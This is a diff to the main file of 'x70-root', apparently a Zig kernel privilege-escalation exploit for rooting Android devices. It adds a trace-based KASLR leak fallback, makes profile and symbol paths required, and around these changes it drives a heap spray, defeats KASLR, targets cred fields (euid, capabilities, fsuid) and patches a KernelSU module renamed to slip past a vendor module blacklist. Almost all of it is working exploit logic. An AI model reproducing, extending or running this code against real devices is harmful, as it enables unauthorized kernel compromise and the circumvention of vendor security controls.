@@ -13,21 +13,23 @@ const Options = struct {
     spray_n: usize = 4096,
     spread_ms: i64 = 300,
     cpu: u32 = 0,
-    profile_path: [*:0]const u8 = config.DEFAULT_PROFILE,
-    profile_explicit: bool = false,
+    profile_path: ?[*:0]const u8 = null,
     ko_path: [*:0]const u8 = config.DEFAULT_KO,
-    syms_path: [*:0]const u8 = config.DEFAULT_SYMS,
+    syms_path: ?[*:0]const u8 = null,
     ksud_path: [*:0]const u8 = config.DEFAULT_KSUD,
     slide: ?u64 = null,
     leak_only: bool = false,
+    leak_mode: ?config.LeakMode = null,
     patch_only: bool = false,
     patch_out: [*:0]const u8 = config.PATCHED_KO,
 };
 
 fn usage() void {
-    sys.log("usage: x70-root [--spray N] [--spread N MS] [--cpu N]\n" ++
-        "  [--profile PATH] [--ko PATH] [--syms PATH] [--ksud PATH]\n" ++
-        "  [--slide HEX] [--leak-only] [--patch-only [--patch-out PATH]]\n", .{});
+    sys.log("usage: x70-root --profile PATH --syms PATH\n" ++
+        "  [--spray N] [--spread N MS] [--cpu N] [--ko PATH] [--ksud PATH]\n" ++
+        "  [--leak-mode auto|uhid|trace] [--trace-leak] [--slide HEX]\n" ++
+        "  [--leak-only] [--patch-only [--patch-out PATH]]\n" ++
+        "  (--syms is not required with --leak-only)\n", .{});
 }
 
 fn readText(path: [*:0]const u8, buf: []u8) []const u8 {
@@ -425,9 +427,14 @@ fn childFinalStage() void {
 
 fn waitChildMain() u8 {
     var profile = config.Profile{};
-    const envp = sys.c.getenv("X70_PROFILE");
-    const ppath: [*:0]const u8 = if (envp) |p| p else config.DEFAULT_PROFILE;
-    config.loadProfile(ppath, &profile) catch {};
+    const envp = sys.c.getenv("X70_PROFILE") orelse {
+        sys.log("[-] child: X70_PROFILE missing\n", .{});
+        return 1;
+    };
+    config.loadProfile(envp, &profile) catch {
+        sys.log("[-] child: profile load failed: {s}\n", .{std.mem.span(envp)});
+        return 1;
+    };
 
     var hello: u32 = config.CHILD_HELLO;
     _ = sys.c.write(4, std.mem.asBytes(&hello), @sizeOf(u32));
@@ -630,7 +637,6 @@ pub fn main(init: std.process.Init.Minimal) u8 {
         } else if (std.mem.eql(u8, a, "--profile") and i + 1 < argc) {
             i += 1;
             opts.profile_path = argv_buf[i].ptr;
-            opts.profile_explicit = true;
         } else if (std.mem.eql(u8, a, "--ko") and i + 1 < argc) {
             i += 1;
             opts.ko_path = argv_buf[i].ptr;
@@ -645,6 +651,11 @@ pub fn main(init: std.process.Init.Minimal) u8 {
             opts.slide = std.fmt.parseInt(u64, argv_buf[i], 0) catch return 2;
         } else if (std.mem.eql(u8, a, "--leak-only")) {
             opts.leak_only = true;
+        } else if (std.mem.eql(u8, a, "--leak-mode") and i + 1 < argc) {
+            i += 1;
+            opts.leak_mode = config.parseLeakMode(argv_buf[i]) catch return 2;
+        } else if (std.mem.eql(u8, a, "--trace-leak")) {
+            opts.leak_mode = .trace;
         } else if (std.mem.eql(u8, a, "--patch-only")) {
             opts.patch_only = true;
         } else if (std.mem.eql(u8, a, "--patch-out") and i + 1 < argc) {
@@ -659,6 +670,12 @@ pub fn main(init: std.process.Init.Minimal) u8 {
         }
     }
 
+    const profile_arg = opts.profile_path orelse {
+        sys.log("[-] --profile PATH is required\n", .{});
+        usage();
+        return 2;
+    };
+
     var rel_buf: [128]u8 = undefined;
     const release = sys.kernelRelease(&rel_buf);
 
@@ -667,17 +684,24 @@ pub fn main(init: std.process.Init.Minimal) u8 {
             sys.log("[-] uname release unavailable\n", .{});
             return 1;
         }
-        var prof = config.Profile{};
+        const syms_arg = opts.syms_path orelse {
+            sys.log("[-] --syms PATH is required with --patch-only\n", .{});
+            usage();
+            return 2;
+        };
         var prof_buf0: [512]u8 = undefined;
-        const pp = resolvePath(opts.profile_path, &prof_buf0);
-        if (sys.c.access(pp, 0) == 0) {
-            config.loadProfile(pp, &prof) catch return 1;
-        } else if (opts.profile_explicit) {
-            sys.log("[-] profile open failed: {s}\n", .{std.mem.span(pp)});
+        var syms_buf0: [512]u8 = undefined;
+        var ko_buf0: [512]u8 = undefined;
+        const pp = resolvePath(profile_arg, &prof_buf0);
+        const sp = resolvePath(syms_arg, &syms_buf0);
+        const ko = resolvePath(opts.ko_path, &ko_buf0);
+        var prof = config.Profile{};
+        config.loadProfile(pp, &prof) catch {
+            sys.log("[-] profile load failed: {s}\n", .{std.mem.span(pp)});
             return 1;
-        }
+        };
         const rn: ?[]const u8 = if (prof.module_blacklist != 0) "kernelsu_lkm" else null;
-        elf.patchKo(opts.ko_path, opts.patch_out, opts.syms_path, opts.slide orelse 0, release, rn) catch return 1;
+        elf.patchKo(ko, opts.patch_out, sp, opts.slide orelse 0, release, rn) catch return 1;
         return 0;
     }
 
@@ -691,32 +715,30 @@ pub fn main(init: std.process.Init.Minimal) u8 {
     var ko_buf: [512]u8 = undefined;
     var syms_buf: [512]u8 = undefined;
     var ksud_buf: [512]u8 = undefined;
-    opts.profile_path = resolvePath(opts.profile_path, &prof_buf);
+    const profile_path = resolvePath(profile_arg, &prof_buf);
     opts.ko_path = resolvePath(opts.ko_path, &ko_buf);
-    opts.syms_path = resolvePath(opts.syms_path, &syms_buf);
     opts.ksud_path = resolvePath(opts.ksud_path, &ksud_buf);
-    _ = sys.c.setenv("X70_PROFILE", opts.profile_path, 1);
+    _ = sys.c.setenv("X70_PROFILE", profile_path, 1);
 
     var profile = config.Profile{};
-    var profile_src: []const u8 = "builtin";
-    if (sys.c.access(opts.profile_path, 0) == 0) {
-        config.loadProfile(opts.profile_path, &profile) catch {
-            sys.log("[-] profile load failed: {s}\n", .{std.mem.span(opts.profile_path)});
-            return 1;
-        };
-        profile_src = std.mem.span(opts.profile_path);
-    } else if (opts.profile_explicit) {
-        sys.log("[-] profile open failed: {s}\n", .{std.mem.span(opts.profile_path)});
+    config.loadProfile(profile_path, &profile) catch {
+        sys.log("[-] profile load failed: {s}\n", .{std.mem.span(profile_path)});
         return 1;
-    }
+    };
+    const profile_src = std.mem.span(profile_path);
     if (opts.slide) |s| {
         profile.slide = s;
         profile.have_slide = true;
     }
-    sys.log("[*] profile={s} worker=0x{x} alts={d} kaslr_idx={d} dev_vals={d} cred_req={d} euid_off=0x{x} cap=0x{x}/0x{x}/0x{x} fsuid_off=0x{x}\n", .{
-        profile_src,       profile.worker_link, profile.n_worker_link_alt, profile.kaslr_idx,
-        profile.dev_vals,  profile.cred_req,    profile.cred_euid_off,     profile.cred_cap1,
-        profile.cred_cap2, profile.cred_cap3,   profile.cred_fsuid_off,
+    sys.log("[*] profile={s} leak_mode={s} uhid_worker=0x{x} uhid_alts={d} kaslr_idx={d} trace_link=0x{x} trace_req={d} trace_site=0x{x} dev_vals={d} cred_req={d} euid_off=0x{x} cap=0x{x}/0x{x}/0x{x} fsuid_off=0x{x}\n", .{
+        profile_src,              @tagName(profile.leak_mode),
+        profile.uhid.worker_link, profile.uhid.n_worker_link_alt,
+        profile.uhid.kaslr_idx,   profile.trace.link,
+        profile.trace.req,        profile.trace.site_low21,
+        profile.dev_vals,         profile.cred_req,
+        profile.cred_euid_off,    profile.cred_cap1,
+        profile.cred_cap2,        profile.cred_cap3,
+        profile.cred_fsuid_off,
     });
     logDiagnostics();
     sys.log("[*] spray={d} spread={d}ms\n", .{ opts.spray_n, opts.spread_ms });
@@ -730,12 +752,45 @@ pub fn main(init: std.process.Init.Minimal) u8 {
     }
 
     var slide: u64 = 0;
-    if (!uhid.leakSlide(&profile, &slide)) {
-        sys.log("[-] KASLR leak failed (use --slide or profile slide=)\n", .{});
+    var used_trace = false;
+    var leak_ok = false;
+    if (profile.have_slide) {
+        slide = profile.slide;
+        leak_ok = true;
+        sys.log("[+] slide (profile) = 0x{x}\n", .{slide});
+    } else {
+        const mode = opts.leak_mode orelse profile.leak_mode;
+        const uhid_configured = profile.uhid.worker_link != 0 or profile.uhid.n_worker_link_alt != 0;
+        const trace_configured = profile.trace.link != 0 and profile.trace.req != 0 and profile.trace.site_low21 != 0;
+        if (mode == .uhid) {
+            sys.log("[*] KASLR leak mode: uhid\n", .{});
+            leak_ok = uhid.leakSlide(&profile, &slide);
+        } else if (mode == .trace) {
+            sys.log("[*] KASLR leak mode: trace\n", .{});
+            used_trace = true;
+            leak_ok = trace.leakSlide(&profile, opts.cpu, &slide);
+        } else {
+            if (uhid_configured) {
+                sys.log("[*] KASLR leak mode: auto (uhid first)\n", .{});
+                leak_ok = uhid.leakSlide(&profile, &slide);
+            } else {
+                sys.log("[*] KASLR leak: uhid not configured, skipping\n", .{});
+            }
+            if (!leak_ok and trace_configured) {
+                sys.log("[*] UHID leak unavailable/failed; trying trace-leak fallback\n", .{});
+                used_trace = true;
+                leak_ok = trace.leakSlide(&profile, opts.cpu, &slide);
+            } else if (!leak_ok) {
+                sys.log("[-] KASLR leak: neither uhid nor trace-leak is configured\n", .{});
+            }
+        }
+    }
+    if (!leak_ok) {
+        sys.log("[-] KASLR leak failed (use --slide or set the selected leak mode in profile)\n", .{});
         return 1;
     }
-    if (!profile.have_slide) {
-        sys.log("[+] worker.func = 0x{x}  slide = 0x{x}\n", .{ profile.worker_link +% slide, slide });
+    if (!profile.have_slide and !used_trace) {
+        sys.log("[+] worker.func = 0x{x}  slide = 0x{x}\n", .{ profile.uhid.worker_link +% slide, slide });
     }
     if (opts.leak_only) return 0;
 
@@ -743,9 +798,15 @@ pub fn main(init: std.process.Init.Minimal) u8 {
         sys.log("[-] uname release unavailable\n", .{});
         return 1;
     }
+    const syms_arg = opts.syms_path orelse {
+        sys.log("[-] --syms PATH is required\n", .{});
+        usage();
+        return 2;
+    };
+    const syms_path = resolvePath(syms_arg, &syms_buf);
     const rename_to: ?[]const u8 = if (profile.module_blacklist != 0) "kernelsu_lkm" else null;
     if (rename_to) |name| sys.log("[*] module name -> {s} (vendor blacklist)\n", .{name});
-    elf.patchKo(opts.ko_path, config.PATCHED_KO, opts.syms_path, slide, release, rename_to) catch {
+    elf.patchKo(opts.ko_path, config.PATCHED_KO, syms_path, slide, release, rename_to) catch {
         sys.log("[-] module pre-patch failed; refusing to load a stale module\n", .{});
         return 1;
     };
